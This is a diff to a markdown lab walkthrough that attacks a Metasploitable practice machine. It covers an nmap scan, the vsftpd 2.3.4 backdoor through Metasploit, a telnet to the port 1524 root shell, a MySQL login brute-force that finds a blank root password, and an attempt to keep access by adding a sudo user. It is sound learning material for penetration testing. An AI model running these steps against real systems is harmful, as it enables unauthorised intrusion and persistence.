@@ -20,6 +20,7 @@
 * `db_nmap -v -T4 -PA -sV --version-all --osscan-guess -A -sS -p 1-65535 192.168.1.83`
 * `services`
 * Listed will be all of the open ports, what is running on those ports, and sometimes the version.
+
 ### Open Ports of Interest (Not all ports are included, just ones that seem vulnerable)
 * Port 21: vsftpd 2.3.4
 * Port 22: OpenSSH 4.7p1 Debian
@@ -35,8 +36,10 @@
 * Port 3306: MySQL 5.0.5.1
 * Port 5432: PostgreSQL DB 8.3.0 - 8.3.7
 * Port 5900: VNC Protocol 3.3
+
 ## Gaining Access via Open Ports
 * Let's try a few ports!!
+
 ### Port 21: vsftpd 2.3.4
 * Using google or msfconsole, find an exploit
 * `search vsftpd`
@@ -47,3 +50,21 @@
 * `set RPORT 21`
 * `run`
 * We now have access to the target as root
+
+### Port 1524: Metasploitable root shell
+* Using google for this one I found an exploit.
+* `telnet 192.168.1.83 1524`
+
+### Port 3306: MySQL 5.0.5.1
+* `search MYSQL 5.0.5.1`
+* A ton of exploits came up, but I went with "scanner/mysql/mysql_login"
+* Set the RHOST, RPORT, USERNAME = ROOT, USER_AS_PASS = true, and change BLANK_PASSWORDS to true
+* `run`
+* MYSQL creds are "root:" which means there is no password. If there was a password, we could create a password file to use on the same exploit and it would try all the passwords.
+* `mysql -h 192.168.1.83 -u root`
+
+## Using our Shells
+* First, I want to ensure access to the target just incase users/passwords get removed.
+* `adduser ben`
+* `usermod -aG sudo ben`
+* The file is blocked so this didn't work. (Looking for a fix)
